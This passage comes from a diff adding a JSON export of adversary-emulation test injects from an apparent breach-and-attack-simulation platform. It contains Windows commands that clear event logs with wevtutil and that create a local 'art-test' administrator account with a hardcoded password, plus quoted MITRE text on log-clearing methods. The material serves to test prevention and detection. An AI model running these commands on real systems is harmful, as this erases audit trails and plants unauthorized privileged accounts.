+            "expectation_score" : 100.0,
+            "expectation_expectation_group" : false,
+            "expectation_expiration_time" : 21600,
+            "expectation_is_multi_selectable" : false
+          }, {
+            "multiSelectable" : false,
+            "expectation_type" : "VULNERABILITY",
+            "expectation_name" : "Vulnerability",
+            "expectation_description" : null,
+            "expectation_score" : 100.0,
+            "expectation_expectation_group" : false,
+            "expectation_expiration_time" : 21600,
+            "expectation_is_multi_selectable" : false
+          } ],
+          "type" : "expectation"
+        }, {
+          "key" : "log_name",
+          "label" : "log_name",
+          "mandatory" : true,
+          "readOnly" : false,
+          "mandatoryGroups" : null,
+          "mandatoryConditionFields" : null,
+          "mandatoryConditionValues" : null,
+          "visibleConditionFields" : null,
+          "visibleConditionValues" : null,
+          "linkedFields" : [ ],
+          "linkedValues" : [ ],
+          "defaultValue" : "System",
+          "type" : "text"
+        } ],
+        "variables" : [ {
+          "key" : "user",
+          "label" : "User that will receive the injection",
+          "type" : "String",
+          "cardinality" : "1",
+          "children" : [ {
+            "key" : "user.id",
+            "label" : "Id of the user in the platform",
+            "type" : "String",
+            "cardinality" : "1",
+            "children" : [ ]
+          }, {
+            "key" : "user.email",
+            "label" : "Email of the user",
+            "type" : "String",
+            "cardinality" : "1",
+            "children" : [ ]
+          }, {
+            "key" : "user.firstname",
+            "label" : "First name of the user",
+            "type" : "String",
+            "cardinality" : "1",
+            "children" : [ ]
+          }, {
+            "key" : "user.lastname",
+            "label" : "Last name of the user",
+            "type" : "String",
+            "cardinality" : "1",
+            "children" : [ ]
+          }, {
+            "key" : "user.lang",
+            "label" : "Language of the user",
+            "type" : "String",
+            "cardinality" : "1",
+            "children" : [ ]
+          } ]
+        }, {
+          "key" : "exercise",
+          "label" : "Exercise of the current injection",
+          "type" : "Object",
+          "cardinality" : "1",
+          "children" : [ {
+            "key" : "exercise.id",
+            "label" : "Id of the exercise in the platform",
+            "type" : "String",
+            "cardinality" : "1",
+            "children" : [ ]
+          }, {
+            "key" : "exercise.name",
+            "label" : "Name of the exercise",
+            "type" : "String",
+            "cardinality" : "1",
+            "children" : [ ]
+          }, {
+            "key" : "exercise.description",
+            "label" : "Description of the exercise",
+            "type" : "String",
+            "cardinality" : "1",
+            "children" : [ ]
+          } ]
+        }, {
+          "key" : "teams",
+          "label" : "List of team names for the injection",
+          "type" : "String",
+          "cardinality" : "n",
+          "children" : [ ]
+        }, {
+          "key" : "player_uri",
+          "label" : "Player interface platform link",
+          "type" : "String",
+          "cardinality" : "1",
+          "children" : [ ]
+        }, {
+          "key" : "challenges_uri",
+          "label" : "Challenges interface platform link",
+          "type" : "String",
+          "cardinality" : "1",
+          "children" : [ ]
+        }, {
+          "key" : "scoreboard_uri",
+          "label" : "Scoreboard interface platform link",
+          "type" : "String",
+          "cardinality" : "1",
+          "children" : [ ]
+        }, {
+          "key" : "lessons_uri",
+          "label" : "Lessons learned interface platform link",
+          "type" : "String",
+          "cardinality" : "1",
+          "children" : [ ]
+        } ],
+        "context" : { },
+        "atomicTesting" : true,
+        "contract_id" : "821d0464-ce4d-41d5-a63d-26ca46611072",
+        "contract_attack_patterns_external_ids" : [ ],
+        "is_atomic_testing" : true,
+        "needs_executor" : true,
+        "platforms" : [ "Windows" ],
+        "domains" : [ {
+          "listened" : true,
+          "domain_id" : "994a38b8-0a97-425c-81c4-ed0923494161",
+          "domain_name" : "Endpoint",
+          "domain_color" : "#389CFF",
+          "domain_created_at" : "2026-07-13T17:17:13.795716Z",
+          "domain_updated_at" : "2026-07-13T17:17:13.795716Z"
+        } ]
+      },
+      "listened" : true,
+      "injector_contract_external_id" : null,
+      "injector_contract_labels" : {
+        "en" : "Clear Logs",
+        "fr" : "Clear Logs"
+      },
+      "injector_contract_manual" : false,
+      "injector_contract_content" : "{\"config\":{\"type\":\"openaev_implant\",\"label\":{\"en\":\"OpenAEV Implant\",\"fr\":\"OpenAEV Implant\"},\"color_dark\":\"#000000\",\"color_light\":\"#000000\"},\"label\":{\"en\":\"Clear Logs\",\"fr\":\"Clear Logs\"},\"manual\":false,\"fields\":[{\"key\":\"assets\",\"label\":\"Source assets\",\"mandatory\":false,\"readOnly\":false,\"mandatoryGroups\":[\"assets\",\"asset_groups\"],\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"visibleConditionFields\":null,\"visibleConditionValues\":null,\"linkedFields\":[],\"linkedValues\":[],\"cardinality\":\"n\",\"defaultValue\":[],\"type\":\"asset\"},{\"key\":\"asset_groups\",\"label\":\"Source asset groups\",\"mandatory\":false,\"readOnly\":false,\"mandatoryGroups\":[\"assets\",\"asset_groups\"],\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"visibleConditionFields\":null,\"visibleConditionValues\":null,\"linkedFields\":[],\"linkedValues\":[],\"cardinality\":\"n\",\"defaultValue\":[],\"type\":\"asset-group\"},{\"key\":\"obfuscator\",\"label\":\"Obfuscators\",\"mandatory\":false,\"readOnly\":false,\"mandatoryGroups\":null,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"visibleConditionFields\":null,\"visibleConditionValues\":null,\"linkedFields\":[],\"linkedValues\":[],\"cardinality\":\"1\",\"defaultValue\":[\"plain-text\"],\"choices\":[{\"label\":\"plain-text\",\"value\":\"plain-text\"}],\"type\":\"choice\"},{\"key\":\"expectations\",\"label\":\"Expectations\",\"mandatory\":false,\"readOnly\":false,\"mandatoryGroups\":null,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"visibleConditionFields\":null,\"visibleConditionValues\":null,\"linkedFields\":[],\"linkedValues\":[],\"cardinality\":\"n\",\"defaultValue\":[],\"predefinedExpectations\":[{\"multiSelectable\":false,\"expectation_type\":\"PREVENTION\",\"expectation_name\":\"Prevention\",\"expectation_description\":null,\"expectation_score\":100.0,\"expectation_expectation_group\":false,\"expectation_expiration_time\":21600,\"expectation_is_multi_selectable\":false},{\"multiSelectable\":false,\"expectation_type\":\"DETECTION\",\"expectation_name\":\"Detection\",\"expectation_description\":null,\"expectation_score\":100.0,\"expectation_expectation_group\":false,\"expectation_expiration_time\":21600,\"expectation_is_multi_selectable\":false}],\"availableExpectations\":[{\"multiSelectable\":false,\"expectation_type\":\"DETECTION\",\"expectation_name\":\"Detection\",\"expectation_description\":null,\"expectation_score\":100.0,\"expectation_expectation_group\":false,\"expectation_expiration_time\":21600,\"expectation_is_multi_selectable\":false},{\"multiSelectable\":false,\"expectation_type\":\"PREVENTION\",\"expectation_name\":\"Prevention\",\"expectation_description\":null,\"expectation_score\":100.0,\"expectation_expectation_group\":false,\"expectation_expiration_time\":21600,\"expectation_is_multi_selectable\":false},{\"multiSelectable\":false,\"expectation_type\":\"VULNERABILITY\",\"expectation_name\":\"Vulnerability\",\"expectation_description\":null,\"expectation_score\":100.0,\"expectation_expectation_group\":false,\"expectation_expiration_time\":21600,\"expectation_is_multi_selectable\":false}],\"type\":\"expectation\"},{\"key\":\"log_name\",\"label\":\"log_name\",\"mandatory\":true,\"readOnly\":false,\"mandatoryGroups\":null,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"visibleConditionFields\":null,\"visibleConditionValues\":null,\"linkedFields\":[],\"linkedValues\":[],\"defaultValue\":\"System\",\"type\":\"text\"}],\"variables\":[{\"key\":\"user\",\"label\":\"User that will receive the injection\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[{\"key\":\"user.id\",\"label\":\"Id of the user in the platform\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"user.email\",\"label\":\"Email of the user\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"user.firstname\",\"label\":\"First name of the user\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"user.lastname\",\"label\":\"Last name of the user\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"user.lang\",\"label\":\"Language of the user\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]}]},{\"key\":\"exercise\",\"label\":\"Exercise of the current injection\",\"type\":\"Object\",\"cardinality\":\"1\",\"children\":[{\"key\":\"exercise.id\",\"label\":\"Id of the exercise in the platform\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"exercise.name\",\"label\":\"Name of the exercise\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"exercise.description\",\"label\":\"Description of the exercise\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]}]},{\"key\":\"teams\",\"label\":\"List of team names for the injection\",\"type\":\"String\",\"cardinality\":\"n\",\"children\":[]},{\"key\":\"player_uri\",\"label\":\"Player interface platform link\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"challenges_uri\",\"label\":\"Challenges interface platform link\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"scoreboard_uri\",\"label\":\"Scoreboard interface platform link\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"lessons_uri\",\"label\":\"Lessons learned interface platform link\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]}],\"context\":{},\"atomicTesting\":true,\"contract_id\":\"821d0464-ce4d-41d5-a63d-26ca46611072\",\"contract_attack_patterns_external_ids\":[],\"is_atomic_testing\":true,\"needs_executor\":true,\"platforms\":[\"Windows\"],\"domains\":[{\"listened\":true,\"domain_id\":\"994a38b8-0a97-425c-81c4-ed0923494161\",\"domain_name\":\"Endpoint\",\"domain_color\":\"#389CFF\",\"domain_created_at\":\"2026-07-13T17:17:13.795716Z\",\"domain_updated_at\":\"2026-07-13T17:17:13.795716Z\"}]}",
+      "injector_contract_custom" : false,
+      "injector_contract_needs_executor" : true,
+      "injector_contract_platforms" : [ "Windows" ],
+      "injector_contract_tags" : [ "a2ab5716-fcd1-451a-bc6d-6e60f7156172", "321a5ff9-aaf1-4a69-9c74-ee62a279d346", "47df5168-71a2-4a5a-b51e-58174c634626", "93dc0c45-8c3f-44ea-9feb-e68995e65324" ],
+      "injector_contract_payload" : {
+        "listened" : true,
+        "payload_id" : "55894468-3a8a-4f35-b917-def39243aac4",
+        "payload_type" : "Command",
+        "payload_name" : "Clear Logs",
+        "payload_description" : "Upon execution this test will clear Windows Event Logs. Open the System.evtx logs at C:\\Windows\\System32\\winevt\\Logs and verify that it is now empty.\n",
+        "payload_platforms" : [ "Windows" ],
+        "payload_cleanup_executor" : null,
+        "payload_cleanup_command" : null,
+        "payload_elevation_required" : true,
+        "payload_arguments" : [ {
+          "type" : "text",
+          "subtype" : null,
+          "key" : "log_name",
+          "default_value" : "System",
+          "description" : null,
+          "separator" : null
+        } ],
+        "payload_prerequisites" : [ ],
+        "payload_external_id" : "e6abb60e-26b8-41da-8aae-0c35174b0967",
+        "payload_source" : "COMMUNITY",
+        "payload_expectations" : [ "PREVENTION", "DETECTION" ],
+        "payload_status" : "UNVERIFIED",
+        "payload_execution_arch" : "ALL_ARCHITECTURES",
+        "payload_collector_type" : "openaev_atomic_red_team",
+        "payload_detection_remediations" : [ ],
+        "payload_output_parsers" : [ ],
+        "payload_created_at" : "2026-07-14T03:16:18.596929Z",
+        "payload_updated_at" : "2026-07-14T03:16:18.596932Z",
+        "command_executor" : "cmd",
+        "command_content" : "wevtutil cl #{log_name}\n"
+      },
+      "injector_contract_created_at" : "2026-07-14T03:16:18.597519Z",
+      "injector_contract_updated_at" : "2026-07-15T07:54:12.286454Z",
+      "injector_contract_attack_patterns" : [ {
+        "attack_pattern_id" : "dc1899d4-580a-453f-a477-6cbca711a805",
+        "attack_pattern_name" : "Clear Windows Event Logs",
+        "attack_pattern_description" : "Adversaries may clear Windows Event Logs to hide the activity of an intrusion. Windows Event Logs are a record of a computer's alerts and notifications. There are three system-defined sources of events: System, Application, and Security, with five event types: Error, Warning, Information, Success Audit, and Failure Audit.\n\nWith administrator privileges, the event logs can be cleared with the following utility commands:\n\n* `wevtutil cl system`\n* `wevtutil cl application`\n* `wevtutil cl security`\n\nThese logs may also be cleared through other mechanisms, such as the event viewer GUI or [PowerShell](https://attack.mitre.org/techniques/T1059/001). For example, adversaries may use the PowerShell command `Remove-EventLog -LogName Security` to delete the Security EventLog and after reboot, disable future logging. Note: events may still be generated and logged in the .evtx file between the time the command is run and the reboot.(Citation: disable_win_evt_logging)\n\nAdversaries may also attempt to clear logs by directly deleting the stored log files within `C:\\Windows\\System32\\winevt\\logs\\`.",
+        "attack_pattern_external_id" : "T1685.005",
+        "attack_pattern_kill_chain_phases" : [ {
+          "phase_id" : "a536abe7-7f82-49b6-993b-339a4b937d31",
+          "phase_external_id" : "TA0112",
+          "phase_stix_id" : "x-mitre-tactic--43c49635-f2fa-44f2-92b9-0ee980bbf4ef",
+          "phase_name" : "Defense Impairment",
+          "phase_shortname" : "defense-impairment",
+          "phase_kill_chain_name" : "mitre-attack",
+          "phase_description" : "The adversary is trying to break security mechanisms, pipelines, and tooling so defenders can’t see or trust what’s happening.\n\nDefense Impairment consists of techniques that degrade, disable, or undermine the effectiveness and trustworthiness of security controls and monitoring mechanisms. These techniques are characterized by direct interference with defensive systems. The goal is to reduce defenders’ ability to detect, interpret, or respond to adversary activity.",
+          "phase_order" : 0
+        } ]
+      } ],
+      "injector_contract_domains" : [ "994a38b8-0a97-425c-81c4-ed0923494161" ],
+      "injector_contract_vulnerabilities" : [ ],
+      "injector_contract_atomic_testing" : true,
+      "injector_contract_import_available" : false,
+      "injector_contract_id" : "821d0464-ce4d-41d5-a63d-26ca46611072",
+      "injector_contract_arch" : "ALL_ARCHITECTURES",
+      "injector_contract_injector_type" : "openaev_implant",
+      "injector_contract_payload_status" : "UNVERIFIED",
+      "injector_contract_injectors" : [ "49229430-b5b5-431f-ba5b-f36f599b0144" ],
+      "injector_contract_injector_names" : {
+        "49229430-b5b5-431f-ba5b-f36f599b0144" : "OpenAEV Implant"
+      }
+    },
+    "inject_tags" : [ ],
+    "inject_teams" : [ ],
+    "inject_documents" : [ ]
+  }, {
+    "inject_id" : "731fb989-e61a-4813-a594-28fad3814b14",
+    "inject_title" : "Create local account with admin privileges",
+    "inject_description" : "",
+    "inject_country" : null,
+    "inject_city" : null,
+    "inject_enabled" : true,
+    "inject_content" : {
+      "expectations" : [ {
+        "multiSelectable" : false,
+        "expectation_type" : "PREVENTION",
+        "expectation_name" : "Prevention",
+        "expectation_description" : null,
+        "expectation_score" : 100,
+        "expectation_expectation_group" : false,
+        "expectation_expiration_time" : 21600,
+        "expectation_is_multi_selectable" : false
+      }, {
+        "multiSelectable" : false,
+        "expectation_type" : "DETECTION",
+        "expectation_name" : "Detection",
+        "expectation_description" : null,
+        "expectation_score" : 100,
+        "expectation_expectation_group" : false,
+        "expectation_expiration_time" : 21600,
+        "expectation_is_multi_selectable" : false
+      } ],
+      "obfuscator" : "plain-text",
+      "password" : "-4RTisCool!-321"
+    },
+    "inject_all_teams" : false,
+    "inject_depends_on" : [ ],
+    "inject_depends_duration" : 60,
+    "inject_injector_contract" : {
+      "convertedContent" : {
+        "config" : {
+          "type" : "openaev_implant",
+          "label" : {
+            "en" : "OpenAEV Implant",
+            "fr" : "OpenAEV Implant"
+          },
+          "color_dark" : "#000000",
+          "color_light" : "#000000"
+        },
+        "label" : {
+          "en" : "Create local account with admin privileges",
+          "fr" : "Create local account with admin privileges"
+        },
+        "manual" : false,
+        "fields" : [ {
+          "key" : "assets",
+          "label" : "Source assets",
+          "mandatory" : false,
+          "readOnly" : false,
+          "mandatoryGroups" : [ "assets", "asset_groups" ],
+          "mandatoryConditionFields" : null,
+          "mandatoryConditionValues" : null,
+          "visibleConditionFields" : null,
+          "visibleConditionValues" : null,
+          "linkedFields" : [ ],
+          "linkedValues" : [ ],
+          "cardinality" : "n",
+          "defaultValue" : [ ],
+          "type" : "asset"
+        }, {
+          "key" : "asset_groups",
+          "label" : "Source asset groups",
+          "mandatory" : false,
+          "readOnly" : false,
+          "mandatoryGroups" : [ "assets", "asset_groups" ],
+          "mandatoryConditionFields" : null,
+          "mandatoryConditionValues" : null,
+          "visibleConditionFields" : null,
+          "visibleConditionValues" : null,
+          "linkedFields" : [ ],
+          "linkedValues" : [ ],
+          "cardinality" : "n",
+          "defaultValue" : [ ],
+          "type" : "asset-group"
+        }, {
+          "key" : "obfuscator",
+          "label" : "Obfuscators",
+          "mandatory" : false,
+          "readOnly" : false,
+          "mandatoryGroups" : null,
+          "mandatoryConditionFields" : null,
+          "mandatoryConditionValues" : null,
+          "visibleConditionFields" : null,
+          "visibleConditionValues" : null,
+          "linkedFields" : [ ],
+          "linkedValues" : [ ],
+          "cardinality" : "1",
+          "defaultValue" : [ "plain-text" ],
+          "choices" : [ {
+            "label" : "plain-text",
+            "value" : "plain-text"
+          } ],
+          "type" : "choice"
+        }, {
+          "key" : "expectations",
+          "label" : "Expectations",
+          "mandatory" : false,
+          "readOnly" : false,
+          "mandatoryGroups" : null,
+          "mandatoryConditionFields" : null,
+          "mandatoryConditionValues" : null,
+          "visibleConditionFields" : null,
+          "visibleConditionValues" : null,
+          "linkedFields" : [ ],
+          "linkedValues" : [ ],
+          "cardinality" : "n",
+          "defaultValue" : [ ],
+          "predefinedExpectations" : [ {
+            "multiSelectable" : false,
+            "expectation_type" : "PREVENTION",
+            "expectation_name" : "Prevention",
+            "expectation_description" : null,
+            "expectation_score" : 100.0,
+            "expectation_expectation_group" : false,
+            "expectation_expiration_time" : 21600,
+            "expectation_is_multi_selectable" : false
+          }, {
+            "multiSelectable" : false,
+            "expectation_type" : "DETECTION",
+            "expectation_name" : "Detection",
+            "expectation_description" : null,
+            "expectation_score" : 100.0,
+            "expectation_expectation_group" : false,
+            "expectation_expiration_time" : 21600,
+            "expectation_is_multi_selectable" : false
+          } ],
+          "availableExpectations" : [ {
+            "multiSelectable" : false,
+            "expectation_type" : "DETECTION",
+            "expectation_name" : "Detection",
+            "expectation_description" : null,
+            "expectation_score" : 100.0,
+            "expectation_expectation_group" : false,
+            "expectation_expiration_time" : 21600,
+            "expectation_is_multi_selectable" : false
+          }, {
+            "multiSelectable" : false,
+            "expectation_type" : "PREVENTION",
+            "expectation_name" : "Prevention",
+            "expectation_description" : null,
+            "expectation_score" : 100.0,
+            "expectation_expectation_group" : false,
+            "expectation_expiration_time" : 21600,
+            "expectation_is_multi_selectable" : false
+          }, {
+            "multiSelectable" : false,
+            "expectation_type" : "VULNERABILITY",
+            "expectation_name" : "Vulnerability",
+            "expectation_description" : null,
+            "expectation_score" : 100.0,
+            "expectation_expectation_group" : false,
+            "expectation_expiration_time" : 21600,
+            "expectation_is_multi_selectable" : false
+          } ],
+          "type" : "expectation"
+        }, {
+          "key" : "password",
+          "label" : "password",
+          "mandatory" : true,
+          "readOnly" : false,
+          "mandatoryGroups" : null,
+          "mandatoryConditionFields" : null,
+          "mandatoryConditionValues" : null,
+          "visibleConditionFields" : null,
+          "visibleConditionValues" : null,
+          "linkedFields" : [ ],
+          "linkedValues" : [ ],
+          "defaultValue" : "-4RTisCool!-321",
+          "type" : "text"
+        } ],
+        "variables" : [ {
+          "key" : "user",
+          "label" : "User that will receive the injection",
+          "type" : "String",
+          "cardinality" : "1",
+          "children" : [ {
+            "key" : "user.id",
+            "label" : "Id of the user in the platform",
+            "type" : "String",
+            "cardinality" : "1",
+            "children" : [ ]
+          }, {
+            "key" : "user.email",
+            "label" : "Email of the user",
+            "type" : "String",
+            "cardinality" : "1",
+            "children" : [ ]
+          }, {
+            "key" : "user.firstname",
+            "label" : "First name of the user",
+            "type" : "String",
+            "cardinality" : "1",
+            "children" : [ ]
+          }, {
+            "key" : "user.lastname",
+            "label" : "Last name of the user",
+            "type" : "String",
+            "cardinality" : "1",
+            "children" : [ ]
+          }, {
+            "key" : "user.lang",
+            "label" : "Language of the user",
+            "type" : "String",
+            "cardinality" : "1",
+            "children" : [ ]
+          } ]
+        }, {
+          "key" : "exercise",
+          "label" : "Exercise of the current injection",
+          "type" : "Object",
+          "cardinality" : "1",
+          "children" : [ {
+            "key" : "exercise.id",
+            "label" : "Id of the exercise in the platform",
+            "type" : "String",
+            "cardinality" : "1",
+            "children" : [ ]
+          }, {
+            "key" : "exercise.name",
+            "label" : "Name of the exercise",
+            "type" : "String",
+            "cardinality" : "1",
+            "children" : [ ]
+          }, {
+            "key" : "exercise.description",
+            "label" : "Description of the exercise",
+            "type" : "String",
+            "cardinality" : "1",
+            "children" : [ ]
+          } ]
+        }, {
+          "key" : "teams",
+          "label" : "List of team names for the injection",
+          "type" : "String",
+          "cardinality" : "n",
+          "children" : [ ]
+        }, {
+          "key" : "player_uri",
+          "label" : "Player interface platform link",
+          "type" : "String",
+          "cardinality" : "1",
+          "children" : [ ]
+        }, {
+          "key" : "challenges_uri",
+          "label" : "Challenges interface platform link",
+          "type" : "String",
+          "cardinality" : "1",
+          "children" : [ ]
+        }, {
+          "key" : "scoreboard_uri",
+          "label" : "Scoreboard interface platform link",
+          "type" : "String",
+          "cardinality" : "1",
+          "children" : [ ]
+        }, {
+          "key" : "lessons_uri",
+          "label" : "Lessons learned interface platform link",
+          "type" : "String",
+          "cardinality" : "1",
+          "children" : [ ]
+        } ],
+        "context" : { },
+        "atomicTesting" : true,
+        "contract_id" : "6cb08b5b-ff19-4327-a79e-e8ed31534b79",
+        "contract_attack_patterns_external_ids" : [ ],
+        "is_atomic_testing" : true,
+        "needs_executor" : true,
+        "platforms" : [ "Windows" ],
+        "domains" : [ {
+          "listened" : true,
+          "domain_id" : "994a38b8-0a97-425c-81c4-ed0923494161",
+          "domain_name" : "Endpoint",
+          "domain_color" : "#389CFF",
+          "domain_created_at" : "2026-07-13T17:17:13.795716Z",
+          "domain_updated_at" : "2026-07-13T17:17:13.795716Z"
+        } ]
+      },
+      "listened" : true,
+      "injector_contract_external_id" : null,
+      "injector_contract_labels" : {
+        "en" : "Create local account with admin privileges",
+        "fr" : "Create local account with admin privileges"
+      },
+      "injector_contract_manual" : false,
+      "injector_contract_content" : "{\"config\":{\"type\":\"openaev_implant\",\"label\":{\"en\":\"OpenAEV Implant\",\"fr\":\"OpenAEV Implant\"},\"color_dark\":\"#000000\",\"color_light\":\"#000000\"},\"label\":{\"en\":\"Create local account with admin privileges\",\"fr\":\"Create local account with admin privileges\"},\"manual\":false,\"fields\":[{\"key\":\"assets\",\"label\":\"Source assets\",\"mandatory\":false,\"readOnly\":false,\"mandatoryGroups\":[\"assets\",\"asset_groups\"],\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"visibleConditionFields\":null,\"visibleConditionValues\":null,\"linkedFields\":[],\"linkedValues\":[],\"cardinality\":\"n\",\"defaultValue\":[],\"type\":\"asset\"},{\"key\":\"asset_groups\",\"label\":\"Source asset groups\",\"mandatory\":false,\"readOnly\":false,\"mandatoryGroups\":[\"assets\",\"asset_groups\"],\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"visibleConditionFields\":null,\"visibleConditionValues\":null,\"linkedFields\":[],\"linkedValues\":[],\"cardinality\":\"n\",\"defaultValue\":[],\"type\":\"asset-group\"},{\"key\":\"obfuscator\",\"label\":\"Obfuscators\",\"mandatory\":false,\"readOnly\":false,\"mandatoryGroups\":null,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"visibleConditionFields\":null,\"visibleConditionValues\":null,\"linkedFields\":[],\"linkedValues\":[],\"cardinality\":\"1\",\"defaultValue\":[\"plain-text\"],\"choices\":[{\"label\":\"plain-text\",\"value\":\"plain-text\"}],\"type\":\"choice\"},{\"key\":\"expectations\",\"label\":\"Expectations\",\"mandatory\":false,\"readOnly\":false,\"mandatoryGroups\":null,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"visibleConditionFields\":null,\"visibleConditionValues\":null,\"linkedFields\":[],\"linkedValues\":[],\"cardinality\":\"n\",\"defaultValue\":[],\"predefinedExpectations\":[{\"multiSelectable\":false,\"expectation_type\":\"PREVENTION\",\"expectation_name\":\"Prevention\",\"expectation_description\":null,\"expectation_score\":100.0,\"expectation_expectation_group\":false,\"expectation_expiration_time\":21600,\"expectation_is_multi_selectable\":false},{\"multiSelectable\":false,\"expectation_type\":\"DETECTION\",\"expectation_name\":\"Detection\",\"expectation_description\":null,\"expectation_score\":100.0,\"expectation_expectation_group\":false,\"expectation_expiration_time\":21600,\"expectation_is_multi_selectable\":false}],\"availableExpectations\":[{\"multiSelectable\":false,\"expectation_type\":\"DETECTION\",\"expectation_name\":\"Detection\",\"expectation_description\":null,\"expectation_score\":100.0,\"expectation_expectation_group\":false,\"expectation_expiration_time\":21600,\"expectation_is_multi_selectable\":false},{\"multiSelectable\":false,\"expectation_type\":\"PREVENTION\",\"expectation_name\":\"Prevention\",\"expectation_description\":null,\"expectation_score\":100.0,\"expectation_expectation_group\":false,\"expectation_expiration_time\":21600,\"expectation_is_multi_selectable\":false},{\"multiSelectable\":false,\"expectation_type\":\"VULNERABILITY\",\"expectation_name\":\"Vulnerability\",\"expectation_description\":null,\"expectation_score\":100.0,\"expectation_expectation_group\":false,\"expectation_expiration_time\":21600,\"expectation_is_multi_selectable\":false}],\"type\":\"expectation\"},{\"key\":\"password\",\"label\":\"password\",\"mandatory\":true,\"readOnly\":false,\"mandatoryGroups\":null,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"visibleConditionFields\":null,\"visibleConditionValues\":null,\"linkedFields\":[],\"linkedValues\":[],\"defaultValue\":\"-4RTisCool!-321\",\"type\":\"text\"}],\"variables\":[{\"key\":\"user\",\"label\":\"User that will receive the injection\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[{\"key\":\"user.id\",\"label\":\"Id of the user in the platform\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"user.email\",\"label\":\"Email of the user\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"user.firstname\",\"label\":\"First name of the user\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"user.lastname\",\"label\":\"Last name of the user\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"user.lang\",\"label\":\"Language of the user\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]}]},{\"key\":\"exercise\",\"label\":\"Exercise of the current injection\",\"type\":\"Object\",\"cardinality\":\"1\",\"children\":[{\"key\":\"exercise.id\",\"label\":\"Id of the exercise in the platform\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"exercise.name\",\"label\":\"Name of the exercise\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"exercise.description\",\"label\":\"Description of the exercise\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]}]},{\"key\":\"teams\",\"label\":\"List of team names for the injection\",\"type\":\"String\",\"cardinality\":\"n\",\"children\":[]},{\"key\":\"player_uri\",\"label\":\"Player interface platform link\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"challenges_uri\",\"label\":\"Challenges interface platform link\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"scoreboard_uri\",\"label\":\"Scoreboard interface platform link\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]},{\"key\":\"lessons_uri\",\"label\":\"Lessons learned interface platform link\",\"type\":\"String\",\"cardinality\":\"1\",\"children\":[]}],\"context\":{},\"atomicTesting\":true,\"contract_id\":\"6cb08b5b-ff19-4327-a79e-e8ed31534b79\",\"contract_attack_patterns_external_ids\":[],\"is_atomic_testing\":true,\"needs_executor\":true,\"platforms\":[\"Windows\"],\"domains\":[{\"listened\":true,\"domain_id\":\"994a38b8-0a97-425c-81c4-ed0923494161\",\"domain_name\":\"Endpoint\",\"domain_color\":\"#389CFF\",\"domain_created_at\":\"2026-07-13T17:17:13.795716Z\",\"domain_updated_at\":\"2026-07-13T17:17:13.795716Z\"}]}",
+      "injector_contract_custom" : false,
+      "injector_contract_needs_executor" : true,
+      "injector_contract_platforms" : [ "Windows" ],
+      "injector_contract_tags" : [ "a2ab5716-fcd1-451a-bc6d-6e60f7156172", "321a5ff9-aaf1-4a69-9c74-ee62a279d346", "93dc0c45-8c3f-44ea-9feb-e68995e65324", "92742bbd-2566-420b-815d-c387e56b1eea" ],
+      "injector_contract_payload" : {
+        "listened" : true,
+        "payload_id" : "1fdd0012-9e2f-417f-bce2-38ad12631963",
+        "payload_type" : "Command",
+        "payload_name" : "Create local account with admin privileges",
+        "payload_description" : "After execution the new account will be active and added to the Administrators group",
+        "payload_platforms" : [ "Windows" ],
+        "payload_cleanup_executor" : "cmd",
+        "payload_cleanup_command" : "net localgroup administrators art-test /delete >nul 2>&1\nnet user art-test /delete >nul 2>&1",
+        "payload_elevation_required" : true,
+        "payload_arguments" : [ {
+          "type" : "text",
+          "subtype" : null,
+          "key" : "password",
+          "default_value" : "-4RTisCool!-321",
+          "description" : null,
+          "separator" : null
+        } ],
+        "payload_prerequisites" : [ ],
+        "payload_external_id" : "a524ce99-86de-4db6-b4f9-e08f35a47a15",
+        "payload_source" : "COMMUNITY",
+        "payload_expectations" : [ "PREVENTION", "DETECTION" ],
+        "payload_status" : "UNVERIFIED",
+        "payload_execution_arch" : "ALL_ARCHITECTURES",
+        "payload_collector_type" : "openaev_atomic_red_team",
+        "payload_detection_remediations" : [ ],
+        "payload_output_parsers" : [ ],
+        "payload_created_at" : "2026-07-14T03:12:42.351271Z",
+        "payload_updated_at" : "2026-07-14T03:12:42.351273Z",
+        "command_executor" : "cmd",
+        "command_content" : "net user art-test /add\nnet user art-test #{password}\nnet localgroup administrators art-test /add"
+      },
+      "injector_contract_created_at" : "2026-07-14T03:12:42.352157Z",
+      "injector_contract_updated_at" : "2026-07-15T07:55:56.046382Z",
+      "injector_contract_attack_patterns" : [ {
